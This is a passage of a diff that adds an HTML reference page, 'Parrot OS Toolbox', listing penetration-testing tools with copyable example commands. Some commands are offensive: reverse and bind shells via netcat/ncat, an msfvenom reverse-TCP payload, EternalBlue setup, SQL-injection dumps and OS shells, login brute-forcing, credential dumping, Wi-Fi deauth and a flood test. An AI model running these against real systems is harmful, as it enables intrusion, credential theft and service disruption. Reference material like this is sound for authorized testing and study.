@@ -1,0 +1,495 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<title>Parrot OS Toolbox</title>
+<meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+<style>
+:root{--bg:#eef3f4;--card:#fff;--ink:#0e2a30;--mut:#53696e;--line:#d3e0e2;--acc:#00796b;--accfg:#fff;--chip:#dfeaec;--star:#e08a00;color-scheme:light}
+@media (prefers-color-scheme:dark){:root:not([data-theme="light"]){--bg:#0a2227;--card:#10333a;--ink:#e3f1f2;--mut:#9ab8bc;--line:#1f4850;--acc:#4fd1c5;--accfg:#06262b;--chip:#16393f;--star:#ffb347;color-scheme:dark}}
+:root[data-theme="dark"]{--bg:#0a2227;--card:#10333a;--ink:#e3f1f2;--mut:#9ab8bc;--line:#1f4850;--acc:#4fd1c5;--accfg:#06262b;--chip:#16393f;--star:#ffb347;color-scheme:dark}
+html{scroll-padding-top:calc(env(safe-area-inset-top,0px) + 145px)}
+*,*::before,*::after{box-sizing:border-box}
+body{margin:0;background:var(--bg);color:var(--ink);font:16px/1.45 system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;padding-top:env(safe-area-inset-top,0px);padding-bottom:calc(env(safe-area-inset-bottom,0px) + 16px);-webkit-text-size-adjust:100%}
+header{position:sticky;top:env(safe-area-inset-top,0px);z-index:9;background:var(--bg);padding:12px 16px 8px;border-bottom:1px solid var(--line)}
+.hdr-row{display:flex;align-items:center;justify-content:space-between;gap:10px}
+h1{margin:0;font:700 clamp(22px,5vw,26px)/1.15 Georgia,"Iowan Old Style",serif;letter-spacing:-.01em}
+.theme-btn{border:1px solid var(--line);background:var(--card);color:var(--ink);border-radius:99px;padding:7px 13px;min-height:36px;font-size:13px;font-weight:600;cursor:pointer;touch-action:manipulation}
+.sub{margin:4px 0 10px;color:var(--mut);font-size:13.5px}
+.search-wrap{position:relative;display:flex;align-items:center}
+input{width:100%;padding:11px 38px 11px 14px;border:1px solid var(--line);border-radius:10px;background:var(--card);color:var(--ink);font-size:16px;line-height:1.3}
+.clear-btn{position:absolute;right:6px;border:0;background:transparent;color:var(--mut);width:32px;height:32px;border-radius:8px;font-size:18px;line-height:1;cursor:pointer;display:none;align-items:center;justify-content:center;touch-action:manipulation}
+.clear-btn.show{display:flex}
+input:focus,button:focus-visible{outline:2px solid var(--acc);outline-offset:2px}
+#chips{display:flex;gap:7px;overflow-x:auto;padding:10px 0 4px;scrollbar-width:none;-webkit-overflow-scrolling:touch}
+#chips::-webkit-scrollbar{display:none}
+.chip{flex:none;border:0;background:var(--chip);color:var(--ink);padding:8px 14px;min-height:36px;border-radius:99px;font-size:14px;cursor:pointer;touch-action:manipulation;white-space:nowrap}
+.chip.on{background:var(--acc);color:var(--accfg);font-weight:600}
+main{padding:10px 16px 28px;max-width:740px;margin:0 auto}
+#count{color:var(--mut);font-size:13px;margin:4px 0 10px}
+.card{background:var(--card);border:1px solid var(--line);border-left:5px solid hsl(var(--h) 50% 48%);border-radius:10px;padding:12px 14px;margin-bottom:10px}
+.top{display:flex;justify-content:space-between;align-items:flex-start;gap:8px}
+h2{margin:0;font:700 18.5px/1.25 Georgia,"Iowan Old Style",serif}
+.card p{margin:4px 0 10px;color:var(--mut);font-size:14.5px}
+.star{border:0;background:none;font-size:24px;line-height:1;color:var(--line);cursor:pointer;padding:4px 8px;min-width:38px;min-height:38px;display:inline-flex;align-items:center;justify-content:center;touch-action:manipulation;border-radius:8px}
+.star.on{color:var(--star)}
+.cmd{display:flex;gap:8px;align-items:center;background:var(--bg);border-radius:8px;padding:6px 6px 6px 10px}
+code{flex:1;min-width:0;overflow-x:auto;white-space:nowrap;font:13px ui-monospace,SFMono-Regular,Menlo,monospace;-webkit-overflow-scrolling:touch}
+code::-webkit-scrollbar{display:none}
+.cmd button{flex:none;border:0;background:var(--acc);color:var(--accfg);padding:8px 13px;min-height:36px;border-radius:7px;font-size:13px;font-weight:600;cursor:pointer;touch-action:manipulation}
+.tag{display:inline-block;margin-top:9px;font-size:12px;color:var(--mut)}
+.empty{text-align:center;color:var(--mut);padding:32px 12px}
+footer{color:var(--mut);font-size:13px;padding-top:8px}
+.cmds{margin-top:9px;border-top:1px dashed var(--line);padding-top:7px}
+.cmds summary{cursor:pointer;color:var(--acc);font-size:13.5px;font-weight:600;list-style:none;padding:4px 0;min-height:34px;display:flex;align-items:center;touch-action:manipulation}
+.cmds summary::-webkit-details-marker{display:none}
+.cmds summary::before{content:'▸ ';margin-right:4px}
+.cmds[open] summary::before{content:'▾ '}
+.cmds ul{list-style:none;margin:6px 0 0;padding:0;display:flex;flex-direction:column;gap:6px}
+.cmds li{background:var(--bg);border-radius:7px;padding:8px 10px;cursor:pointer;transition:background .15s;touch-action:manipulation}
+.cmds li.copied{background:var(--acc)}
+.cmds li.copied code,.cmds li.copied span{color:var(--accfg)}
+.cmds code{display:block;font:12.5px ui-monospace,SFMono-Regular,Menlo,monospace;overflow-x:auto;white-space:pre;-webkit-overflow-scrolling:touch}
+.cmds span{display:block;font-size:11.5px;color:var(--mut);margin-top:2px}
+.cmds li.copied span{color:var(--accfg);opacity:.9}
+.toast{position:fixed;left:50%;bottom:calc(env(safe-area-inset-bottom,0px) + 18px);transform:translateX(-50%) translateY(16px);background:var(--ink);color:var(--bg);padding:8px 14px;border-radius:99px;font-size:13px;font-weight:600;opacity:0;pointer-events:none;transition:opacity .18s,transform .18s;z-index:20;white-space:nowrap}
+.toast.show{opacity:1;transform:translateX(-50%) translateY(0)}
+</style>
+</head>
+<body>
+<header>
+  <div class="hdr-row">
+    <h1>Parrot OS Toolbox</h1>
+    <button id="themeToggle" class="theme-btn" type="button" aria-label="Toggle color theme">Theme</button>
+  </div>
+  <p class="sub">Search, filter by category, or save favorites. Expand a tool for example commands — tap one to copy.</p>
+  <div class="search-wrap">
+    <input id="q" type="search" placeholder="Search tools, packages, or commands…" autocomplete="off" enterkeyhint="search">
+    <button id="clearQ" class="clear-btn" type="button" aria-label="Clear search">×</button>
+  </div>
+  <div id="chips" role="group" aria-label="Categories"></div>
+</header>
+<main>
+  <div id="count"></div>
+  <div id="list"></div>
+  <footer>Use these only on systems you own or have written permission to test. If an install fails, run <code style="display:inline">apt search name</code> because package names can differ by release.</footer>
+</main>
+<div id="toast" class="toast" role="status" aria-live="polite"></div>
+<script>
+const CATS={recon:['Recon',190],vuln:['Vulnerability scan',45],web:['Web apps',260],pw:['Passwords',340],wifi:['Wireless',170],exp:['Exploitation',10],net:['Sniff & spoof',220],post:['Post-exploit & AD',290],re:['Reverse eng.',30],for:['Forensics',130],anon:['Privacy',150]};
+const RAW=`Nmap|recon|Port, service and OS scanner; the usual first step
+Masscan|recon|Very fast internet-scale port scanner
+Amass|recon|Subdomain enumeration and attack-surface mapping
+theHarvester|recon|Gathers emails, hosts and subdomains from public sources|theharvester
+Recon-ng|recon|Modular OSINT framework with a Metasploit-style shell|recon-ng
+Maltego|recon|Graph-based OSINT and link analysis|maltego
+DNSRecon|recon|DNS enumeration, zone transfers and brute force|dnsrecon
+DNSenum|recon|Enumerates DNS records and subdomains|dnsenum
+Fierce|recon|Locates non-contiguous IP space through DNS|fierce
+Sublist3r|recon|Subdomain discovery through search engines|sublist3r
+SpiderFoot|recon|Automated OSINT collection and correlation|spiderfoot
+Sherlock|recon|Hunts a username across social networks|sherlock
+Netdiscover|recon|ARP scanner for local network discovery|netdiscover
+Hping3|recon|Crafts TCP/IP packets for scanning and firewall tests|hping3
+Enum4linux|recon|Enumerates users and shares on SMB hosts|enum4linux
+SMBMap|recon|Lists SMB shares and their permissions|smbmap
+Ncat|recon|Nmap's netcat with SSL and proxy support|ncat
+Netcat|recon|Reads and writes data over TCP/UDP|netcat-traditional
+OpenVAS (GVM)|vuln|Full vulnerability scanner with a web console|gvm
+Nikto|vuln|Web server scanner for risky files and old software|nikto
+Nuclei|vuln|Template-based vulnerability scanner|nuclei
+Lynis|vuln|Security audit for Linux and Unix hosts|lynis
+Searchsploit|vuln|Offline Exploit-DB search from the terminal|exploitdb
+SSLscan|vuln|Checks which SSL/TLS ciphers a server accepts|sslscan
+SSLyze|vuln|Fast TLS configuration analyzer|sslyze
+testssl.sh|vuln|Tests TLS ciphers and known protocol flaws|testssl.sh
+WhatWeb|vuln|Fingerprints web technologies|whatweb
+Wafw00f|vuln|Detects which web application firewall is in use|wafw00f
+Legion|vuln|GUI for recon and scanning that wraps Nmap and others|legion
+Yersinia|vuln|Layer 2 attack framework (STP, DTP, DHCP)|yersinia
+Burp Suite|web|Intercepting proxy for manual web testing|burpsuite
+OWASP ZAP|web|Open-source web proxy and active scanner|zaproxy
+SQLmap|web|Automates SQL injection detection and exploitation|sqlmap
+WPScan|web|WordPress vulnerability scanner|wpscan
+Gobuster|web|Brute-forces directories, DNS names and vhosts|gobuster
+Dirb|web|Classic web content scanner|dirb
+DirBuster|web|Java GUI directory brute-forcer|dirbuster
+ffuf|web|Fast fuzzer for paths, parameters and vhosts|ffuf
+Wfuzz|web|Flexible web application fuzzer|wfuzz
+Commix|web|Finds and exploits command injection|commix
+Skipfish|web|Active web application reconnaissance scanner|skipfish
+Wapiti|web|Black-box web vulnerability scanner|wapiti
+JoomScan|web|Joomla vulnerability scanner|joomscan
+DAVTest|web|Tests WebDAV servers for exploitable uploads|davtest
+BeEF|web|Browser exploitation framework for XSS testing|beef-xss
+Hashcat|pw|GPU-accelerated password recovery|hashcat
+John the Ripper|pw|Classic CPU hash cracker|john
+Hydra|pw|Online brute-forcer for SSH, FTP, HTTP and more|hydra
+Medusa|pw|Parallel network login brute-forcer|medusa
+Patator|pw|Modular multi-protocol brute-forcer|patator
+Ncrack|pw|Nmap-family network authentication cracker|ncrack
+Crunch|pw|Generates custom wordlists from patterns|crunch
+CeWL|pw|Builds wordlists by spidering a target site|cewl
+CUPP|pw|Builds wordlists from a person's profile details|cupp
+hashid|pw|Identifies hash types|hashid
+Ophcrack|pw|Rainbow-table cracker for Windows hashes|ophcrack
+chntpw|pw|Resets Windows local passwords offline|chntpw
+Wordlists|pw|Rockyou and others in /usr/share/wordlists|wordlists
+Aircrack-ng|wifi|Suite for capturing and cracking WEP/WPA|aircrack-ng
+Airgeddon|wifi|Menu-driven wireless audit framework|airgeddon
+Wifite|wifi|Automated wireless auditor|wifite
+Kismet|wifi|Wireless detector, sniffer and IDS|kismet
+Reaver|wifi|Brute-forces WPS PINs|reaver
+Bully|wifi|Another WPS brute-force implementation|bully
+Pixiewps|wifi|Offline WPS Pixie Dust attack|pixiewps
+hcxtools|wifi|Converts captures for Hashcat, including PMKID|hcxtools
+hcxdumptool|wifi|Captures WPA handshakes and PMKIDs|hcxdumptool
+MDK4|wifi|Wireless stress-test and deauth toolkit|mdk4
+Fern WiFi Cracker|wifi|GUI for wireless auditing|fern-wifi-cracker
+Wifiphisher|wifi|Rogue access point framework for awareness tests|wifiphisher
+coWPAtty|wifi|Offline WPA-PSK dictionary attacks|cowpatty
+Macchanger|wifi|Changes a network interface's MAC address|macchanger
+Metasploit Framework|exp|The standard exploitation framework, with msfconsole and msfvenom|metasploit-framework
+Armitage|exp|GUI front-end for Metasploit|armitage
+Social-Engineer Toolkit|exp|Phishing and social-engineering test framework|set
+RouterSploit|exp|Exploitation framework for routers and embedded devices|routersploit
+pwntools|exp|Python library for CTFs and exploit development|python3-pwntools
+Ropper|exp|Finds ROP gadgets in binaries|ropper
+GDB|exp|GNU debugger, a staple of exploit development|gdb
+Wireshark|net|Packet analyzer with deep protocol dissection|wireshark
+TShark|net|Wireshark's command-line capture tool|tshark
+tcpdump|net|Lightweight packet capture|tcpdump
+Bettercap|net|Framework for MITM, Wi-Fi and BLE testing|bettercap
+Ettercap|net|Classic MITM suite with a GUI|ettercap-graphical
+Responder|net|LLMNR/NBT-NS poisoner that captures hashes|responder
+dsniff|net|Suite with arpspoof, urlsnarf and dnsspoof|dsniff
+mitmproxy|net|Interactive HTTPS intercepting proxy|mitmproxy
+Scapy|net|Python packet crafting and manipulation|python3-scapy
+Driftnet|net|Shows images seen in network traffic|driftnet
+tcpreplay|net|Replays captured traffic|tcpreplay
+Proxychains|net|Routes any program through proxy chains|proxychains4
+Impacket|post|Python protocol library with psexec, secretsdump and more|python3-impacket
+NetExec|post|AD and network credential testing (CrackMapExec successor)|netexec
+Evil-WinRM|post|WinRM shell for pentesting|evil-winrm
+BloodHound|post|Maps attack paths in Active Directory|bloodhound
+Mimikatz|post|Windows credential extraction (Windows binaries)|mimikatz
+PowerSploit|post|PowerShell post-exploitation modules|powersploit
+PEASS-ng|post|LinPEAS and WinPEAS privilege-escalation checks|peass
+Chisel|post|Fast TCP/UDP tunnel over HTTP|chisel
+sshuttle|post|VPN-style pivoting over SSH|sshuttle
+Socat|post|Multipurpose relay for pivoting and port forwarding|socat
+smbclient|post|SMB/CIFS client for shares|smbclient
+Ghidra|re|NSA's disassembler and decompiler|ghidra
+Radare2|re|Command-line reverse engineering framework|radare2
+Cutter|re|GUI built on the Rizin engine|cutter
+Binwalk|re|Firmware analysis and extraction|binwalk
+Apktool|re|Decodes and rebuilds Android APKs|apktool
+jadx|re|Decompiles Android DEX to Java|jadx
+dex2jar|re|Converts .dex files to .jar|dex2jar
+edb-debugger|re|Linux GUI debugger|edb-debugger
+YARA|re|Pattern matching for file classification|yara
+strace|re|Traces system calls|strace
+ltrace|re|Traces library calls|ltrace
+UPX|re|Packs and unpacks executables|upx-ucl
+Autopsy|for|GUI digital forensics platform|autopsy
+The Sleuth Kit|for|Command-line disk image analysis|sleuthkit
+Volatility 3|for|Memory forensics framework|volatility3
+Foremost|for|Carves files out of raw data|foremost
+Scalpel|for|Fast file carver|scalpel
+PhotoRec|for|Recovers lost files, part of TestDisk|testdisk
+bulk_extractor|for|Pulls emails, URLs and card numbers from images|bulk-extractor
+ExifTool|for|Reads and writes file metadata|libimage-exiftool-perl
+Steghide|for|Hides and extracts data in images and audio|steghide
+Stegseek|for|Fast steghide password cracker|stegseek
+Guymager|for|Forensic disk imaging GUI|guymager
+ddrescue|for|Recovers data from failing drives|gddrescue
+chkrootkit|for|Checks a system for known rootkits|chkrootkit
+rkhunter|for|Rootkit and backdoor scanner|rkhunter
+AnonSurf|anon|Parrot's one-command system-wide Tor tunnel|anonsurf
+Tor|anon|Onion routing client|tor
+Tor Browser|anon|Hardened browser that runs over Tor|torbrowser-launcher
+OnionShare|anon|Shares files over Tor|onionshare
+I2P|anon|Anonymous overlay network|i2p
+VeraCrypt|anon|Disk and volume encryption|veracrypt
+GnuPG|anon|Encrypts and signs data|gnupg
+BleachBit|anon|Wipes traces and free space|bleachbit
+WireGuard|anon|Fast, simple VPN|wireguard
+OpenVPN|anon|Widely used VPN client|openvpn
+KeePassXC|anon|Offline password manager|keepassxc`;
+
+const CMDS={
+'Nmap':[['nmap -sV -sC 192.168.1.10','version detection + default scripts'],['nmap -p- -T4 192.168.1.10','scan all 65,535 ports'],['nmap -A 192.168.1.0/24','OS detection, scripts, traceroute on a subnet'],['nmap -sU -p 53,161,500 192.168.1.10','scan common UDP ports'],['nmap -sn 192.168.1.0/24','ping sweep, no port scan'],['nmap --script vuln 192.168.1.10','run vulnerability-detection scripts'],['nmap -sS -Pn -p 22,80,443 target','stealth SYN scan, skip host discovery'],['nmap -oA scan_results target','save results in all formats'],['nmap --script smb-vuln* -p445 target','check SMB for known vulnerabilities'],['nmap -sV --version-intensity 9 target','more aggressive version detection'],['nmap -iL targets.txt -oN out.txt','scan a list of hosts from a file'],['nmap --top-ports 100 target','scan only the 100 most common ports']],
+'Nikto':[['nikto -h http://target','basic web server scan'],['nikto -h target -p 80,443','scan multiple ports'],['nikto -h target -ssl','force an SSL connection'],['nikto -h target -Tuning 9','only report the most interesting findings'],['nikto -h target -o report.html -Format html','save an HTML report'],['nikto -h target -evasion 1','basic IDS evasion encoding'],['nikto -h target -useproxy http://127.0.0.1:8080','route the scan through Burp'],['nikto -h target -Cgidirs all','check all known CGI directories'],['nikto -h target -id user:pass','authenticate with basic auth'],['nikto -update','refresh the plugin and database files']],
+'SQLmap':[['sqlmap -u "http://t/x?id=1" --batch','quick automated scan, default answers'],['sqlmap -u "http://t/x?id=1" --dbs','list available databases'],['sqlmap -u url -D db --tables','list tables in a database'],['sqlmap -u url -D db -T users --dump',"dump a table's contents"],['sqlmap -u url --os-shell','try to get an interactive OS shell'],['sqlmap -r request.txt','reuse a request captured from Burp'],['sqlmap -u url --level 5 --risk 3','deeper, higher-risk test coverage'],['sqlmap -u url --tamper=space2comment','bypass a simple WAF filter'],['sqlmap -u url --cookie="PHPSESSID=x" --dbs','scan as an authenticated session'],['sqlmap -u url --current-user --current-db','identify the current DB context'],['sqlmap -u url --technique=BEU','restrict to specific injection techniques'],['sqlmap -u url --dump-all --exclude-sysdbs','dump every non-system database']],
+'Gobuster':[['gobuster dir -u http://target -w wordlist.txt','directory brute force'],['gobuster dir -u http://target -w wl.txt -x php,txt','include file extensions'],['gobuster dns -d target.com -w subdomains.txt','subdomain brute force'],['gobuster vhost -u http://target -w wl.txt','virtual host discovery'],['gobuster dir -u http://target -w wl.txt -s 200,301','filter by status code'],['gobuster dir -u http://target -w wl.txt -t 50','run 50 concurrent threads'],['gobuster dir -u http://target -w wl.txt -o out.txt','save results to a file'],['gobuster dir -u https://target -k -w wl.txt','ignore TLS certificate errors'],['gobuster fuzz -u http://target/FUZZ -w wl.txt','generic fuzzing mode'],['gobuster dir -u http://target -w wl.txt -H "Cookie: a=1"','add a custom header']],
+'Hashcat':[['hashcat -m 0 -a 0 hashes.txt rockyou.txt','MD5 dictionary attack'],['hashcat -m 1000 -a 0 hash.txt rockyou.txt','crack NTLM hashes'],['hashcat -m 1800 -a 0 hash.txt rockyou.txt','crack Linux sha512crypt hashes'],['hashcat -m 0 -a 3 hash.txt ?a?a?a?a?a?a','pure brute-force mask attack'],['hashcat -m 2500 capture.hccapx rockyou.txt','crack a WPA/WPA2 handshake'],['hashcat -m 22000 capture.hc22000 rockyou.txt','newer WPA handshake format'],['hashcat -m 0 hash.txt rockyou.txt -r rules/best64.rule','dictionary + rule mangling'],['hashcat --show hash.txt','show already-cracked results'],['hashcat -m 0 -a 6 hash.txt rockyou.txt ?d?d','dictionary + mask hybrid attack'],['hashcat -m 5600 hash.txt rockyou.txt','crack NetNTLMv2 hashes'],['hashcat -b','benchmark the GPU or CPU'],['hashcat -m 1000 hash.txt rockyou.txt --username','hash file includes usernames']],
+'Hydra':[['hydra -l admin -P rockyou.txt target ssh','SSH brute force, one username'],['hydra -L users.txt -P pass.txt target ftp','FTP with user and password lists'],['hydra -l admin -P pass.txt target http-post-form "/login:user=^USER^&pass=^PASS^:F=failed"','web login form'],['hydra -l root -p toor target ssh -t 4','limit to 4 parallel tasks'],['hydra -L users.txt -p Summer2024 target rdp','RDP with one candidate password'],['hydra -l admin -P pass.txt target smb','SMB login brute force'],['hydra -l admin -P pass.txt -s 8080 target http-get /admin','custom port, protected page'],['hydra -l admin -P pass.txt target mysql','MySQL login brute force'],['hydra -C combo.txt target ssh','user:pass combo list'],['hydra -l admin -P pass.txt target ssh -o found.txt','save results to a file']],
+'John the Ripper':[['john hashes.txt','auto-detect format and crack'],['john --wordlist=rockyou.txt hashes.txt','dictionary attack'],['john --format=NT hashes.txt','specify the hash format explicitly'],['john --show hashes.txt','show already-cracked passwords'],['john --incremental hashes.txt','pure brute-force mode'],['unshadow passwd shadow > combined.txt','merge passwd and shadow files first'],['john --wordlist=rockyou.txt --rules combined.txt','dictionary attack with mangling rules'],['zip2john archive.zip > zip.hash','extract a crackable hash from a zip'],['ssh2john id_rsa > ssh.hash','extract a crackable hash from an SSH key'],['john --session=mysession hashes.txt','name a session so it can be resumed']],
+'Aircrack-ng':[['airmon-ng start wlan0','enable monitor mode on an adapter'],['airodump-ng wlan0mon','list nearby networks and clients'],['airodump-ng -c 6 --bssid AA:BB:CC:DD:EE:FF -w cap wlan0mon','capture traffic on one AP'],['aireplay-ng --deauth 10 -a AA:BB:CC:DD:EE:FF wlan0mon','deauth clients to force a handshake'],['aircrack-ng -w rockyou.txt cap-01.cap','crack a captured handshake'],['airmon-ng check kill','stop processes that interfere with monitor mode'],['airodump-ng --encrypt WPA wlan0mon','show only WPA-encrypted networks'],['aireplay-ng -9 wlan0mon',"test the adapter's injection support"],['airbase-ng -e "FreeWiFi" -c 6 wlan0mon','stand up a fake access point'],['airdecap-ng -w password cap-01.cap','decrypt a captured file'],['airmon-ng stop wlan0mon','return the adapter to managed mode'],['airodump-ng -w cap --output-format pcap wlan0mon','save the capture directly as pcap']],
+'Metasploit Framework':[['msfconsole','launch the framework console'],['search type:exploit platform:windows smb','search for a matching exploit module'],['use exploit/windows/smb/ms17_010_eternalblue','select a module'],['set RHOSTS 192.168.1.10','set the target host'],['set PAYLOAD windows/x64/meterpreter/reverse_tcp','choose a payload'],['set LHOST 192.168.1.5','set your listener address'],['run','launch the exploit (exploit also works)'],['use auxiliary/scanner/portscan/tcp','use an auxiliary scanner module'],['msfvenom -p windows/meterpreter/reverse_tcp LHOST=ip LPORT=4444 -f exe -o shell.exe','build a standalone payload'],['sessions -l','list active sessions'],['sessions -i 1','interact with session 1'],['db_nmap -sV 192.168.1.0/24','scan and store results in the Metasploit DB']],
+'Netcat':[['nc -lvnp 4444','listen for a reverse shell'],['nc target 4444','connect to a listening port'],['nc -zv target 20-100','scan a range of ports'],['nc -lvnp 4444 > file.out','receive a file'],['nc target 4444 < file.in','send a file'],['ncat --ssl -lvnp 4444','TLS-encrypted listener'],['nc -e /bin/bash target 4444','spawn a shell back to a listener'],['nc -vn target 80','banner-grab a service'],['ncat --exec "/bin/bash" -l 4444 --keep-open','persistent shell listener'],['nc -u -lvnp 4444','UDP listener']],
+'Impacket':[['secretsdump.py domain/user:pass@target','dump SAM, LSA and NTDS hashes'],['psexec.py domain/user:pass@target','get a SYSTEM shell'],['wmiexec.py domain/user:pass@target','semi-interactive shell over WMI'],['smbexec.py domain/user:pass@target','shell via a temporary SMB service'],['GetNPUsers.py domain/ -usersfile users.txt -no-pass','AS-REP roasting'],['GetUserSPNs.py domain/user:pass -request','Kerberoasting'],['ntlmrelayx.py -tf targets.txt -smb2support','relay captured NTLM authentication'],['mssqlclient.py domain/user:pass@target','interactive MSSQL client'],['smbclient.py domain/user:pass@target','interactive SMB shell'],['lookupsid.py domain/user:pass@target','enumerate SIDs and usernames']],
+'Binwalk':[['binwalk firmware.bin','scan for embedded files and signatures'],['binwalk -e firmware.bin','extract identified files'],['binwalk -Me firmware.bin','extract recursively'],['binwalk -A firmware.bin','scan for executable code'],["binwalk --dd='.*' firmware.bin",'extract every signature match'],['binwalk -E firmware.bin','entropy analysis to spot compression'],['binwalk -l firmware.bin','list matches without extracting'],['binwalk --signature firmware.bin','signature-only scan']],
+'Volatility 3':[['vol -f mem.dmp windows.info','identify the OS and build'],['vol -f mem.dmp windows.pslist','list running processes'],['vol -f mem.dmp windows.pstree','process tree view'],['vol -f mem.dmp windows.netscan','network connections found in memory'],['vol -f mem.dmp windows.cmdline','show process command lines'],['vol -f mem.dmp windows.hashdump','dump password hashes'],['vol -f mem.dmp windows.malfind','find possibly injected code'],['vol -f mem.dmp windows.filescan','search for files referenced in memory'],['vol -f mem.dmp windows.dumpfiles --pid 1234','dump files from one process'],['vol -f mem.dmp windows.registry.hivelist','list registry hives in memory']],
+'GnuPG':[['gpg --gen-key','create a new keypair'],['gpg --list-keys','list public keys'],['gpg --encrypt --recipient name file.txt','encrypt a file for someone'],['gpg --decrypt file.txt.gpg','decrypt a file'],['gpg --sign file.txt','sign a file'],['gpg --verify file.txt.sig','verify a signature'],['gpg --export --armor name > pub.asc','export a public key'],['gpg --import pub.asc',"import someone's public key"],['gpg -c file.txt','symmetric, passphrase-only encryption'],['gpg --list-secret-keys','list your private keys']],
+'Masscan':[['masscan -p80,443 10.0.0.0/8 --rate=10000','fast scan of two ports across a large range'],['masscan -p1-65535 192.168.1.0/24 --rate=1000','scan all ports, rate-limited'],['masscan -p80 0.0.0.0/0 --excludefile exclude.txt','internet-wide scan with exclusions'],['masscan -iL targets.txt -p22,3389','scan a list of hosts from a file'],['masscan -p80,443 192.168.1.0/24 -oX out.xml','save results as XML'],['masscan --top-ports 100 192.168.1.0/24','scan the 100 most common ports'],['masscan -p80 192.168.1.0/24 --banners','grab service banners']],
+'Amass':[['amass enum -d target.com','passive and active subdomain enumeration'],['amass enum -passive -d target.com','passive sources only, no DNS resolution'],['amass intel -d target.com','discover related domains and ASNs'],['amass enum -d target.com -o out.txt','save results to a file'],['amass enum -d target.com -brute -w wordlist.txt','brute-force subdomains'],['amass viz -d target.com -d3','visualize the collected data']],
+'theHarvester':[['theHarvester -d target.com -b google','harvest from Google'],['theHarvester -d target.com -b all','query all supported sources'],['theHarvester -d target.com -l 500 -b bing','limit to 500 results'],['theHarvester -d target.com -b linkedin','harvest employee names'],['theHarvester -d target.com -f report','save results to a file'],['theHarvester -d target.com -b shodan','pull hosts from Shodan']],
+'Recon-ng':[['recon-ng','launch the interactive shell'],['workspaces create client1','create a new workspace'],['marketplace install recon/domains-hosts/hackertarget','install a module'],['modules load recon/domains-hosts/hackertarget','load a module'],['options set SOURCE target.com',"set the module's target"],['run','execute the loaded module']],
+'Maltego':[['maltego','launch the GUI — most work happens on the graph canvas'],['maltego -v','print the installed version'],['File > Import Graph','load a saved investigation'],['Right-click an entity > Run Transform','pivot from a domain, email or person'],['Export > Export to Table','save graph results as CSV']],
+'DNSRecon':[['dnsrecon -d target.com','standard DNS enumeration'],['dnsrecon -d target.com -t axfr','attempt a zone transfer'],['dnsrecon -d target.com -D subdomains.txt -t brt','brute-force subdomains'],['dnsrecon -d target.com -t std','standard record enumeration (A, MX, NS...)'],['dnsrecon -d target.com -t rvl -r 192.168.1.0/24','reverse lookup across a range'],['dnsrecon -d target.com -x out.xml','save results as XML'],['dnsrecon -d target.com -g','Google dork-based enumeration']],
+'DNSenum':[['dnsenum target.com','standard enumeration run'],['dnsenum --threads 10 target.com','speed up with more threads'],['dnsenum -f subdomains.txt target.com','brute-force with a wordlist'],['dnsenum --dnsserver 8.8.8.8 target.com','use a specific resolver'],['dnsenum --noreverse target.com','skip reverse lookups'],['dnsenum -o out.xml target.com','save results as XML']],
+'Fierce':[['fierce --domain target.com','standard domain scan'],['fierce --domain target.com --subdomains admin,vpn,dev','check specific subdomain names'],['fierce --domain target.com --wide','scan the whole class-C range on a hit'],['fierce --domain target.com --dns-servers 8.8.8.8','use a specific resolver'],['fierce --domain target.com --traverse 10','check 10 IPs around each hit']],
+'Sublist3r':[['sublist3r -d target.com','standard subdomain enumeration'],['sublist3r -d target.com -b','include brute-force mode'],['sublist3r -d target.com -t 50','use 50 threads'],['sublist3r -d target.com -o out.txt','save results to a file'],['sublist3r -d target.com -e google,bing','use specific search engines']],
+'SpiderFoot':[['sf.py -l 127.0.0.1:5001','start the web UI'],['sf.py -s target.com -m sfp_dnsresolve -q','single-module CLI scan'],['sf.py -s target.com -t DOMAIN_NAME -o csv','scan and export as CSV'],['sf.py -s target.com -u all','run every available module'],['sf.py -s target.com -x','strip empty results from output']],
+'Sherlock':[['sherlock username','search one username across sites'],['sherlock user1 user2','check multiple usernames at once'],['sherlock username --timeout 10','adjust the request timeout'],['sherlock username --print-found','only print sites where it was found'],['sherlock username -o results.txt','save results to a file']],
+'Netdiscover':[['netdiscover -r 192.168.1.0/24','scan a specific range'],['netdiscover -i wlan0','scan on a specific interface'],['netdiscover -p','passive mode, just listen for ARP traffic'],['netdiscover -l targets.txt','scan a list of ranges from a file'],['netdiscover -f','show the full ARP scan report'],['netdiscover -c 3','repeat the scan 3 times']],
+'Hping3':[['hping3 -S target -p 80','send a single SYN packet to a port'],['hping3 -S target -p 80 -c 5','send 5 SYN packets'],['hping3 --flood target -p 80','flood test — only on your own systems'],['hping3 -1 target','ICMP mode, acts like ping'],['hping3 -A target -p 80','send ACK packets to probe a firewall'],['hping3 -S target --scan 1-1000','scan a port range'],['hping3 -S target -p 80 --traceroute','traceroute using crafted packets']],
+'Enum4linux':[['enum4linux -a target','run all basic enumeration checks'],['enum4linux -U target','enumerate users only'],['enum4linux -S target','enumerate shares only'],['enum4linux -o target','enumerate OS information'],['enum4linux -u user -p pass target','authenticate with known credentials'],['enum4linux -P target','enumerate password policy']],
+'SMBMap':[['smbmap -H target','list shares with a null session'],['smbmap -H target -u user -p pass','list shares with credentials'],['smbmap -H target -r sharename','recurse into a share'],['smbmap -H target -u user -p pass -x "whoami"','execute a command'],['smbmap -H target --download "share/file.txt"','download a file'],['smbmap -H target -u user -p pass -R','list recursively from the root']],
+'Ncat':[['ncat -lvnp 4444','listen on a port'],['ncat target 4444','connect to a listening port'],['ncat --ssl -lvnp 4444','TLS-encrypted listener'],['ncat target 4444 --exec /bin/bash','serve a shell to a connecting client'],['ncat -u -lvnp 4444','UDP listener'],['ncat --proxy 127.0.0.1:8080 target 80','connect through a proxy']],
+'OpenVAS (GVM)':[['gvm-setup','initial setup and feed sync — run once after install'],['gvm-start','start the GVM services'],['gvm-check-setup','verify the installation is healthy'],['gvm-stop','stop the GVM services'],['gvm-feed-update','refresh vulnerability feeds'],['xdg-open https://127.0.0.1:9392','open the local GVM web UI']],
+'Nuclei':[['nuclei -u https://target','scan a URL with default templates'],['nuclei -l targets.txt','scan a list of URLs'],['nuclei -u target -t cves/','run only CVE templates'],['nuclei -u target -severity critical,high','filter by severity'],['nuclei -update-templates','refresh the template database'],['nuclei -u target -o results.txt','save results to a file'],['nuclei -u target -tags sqli,xss','run templates with specific tags']],
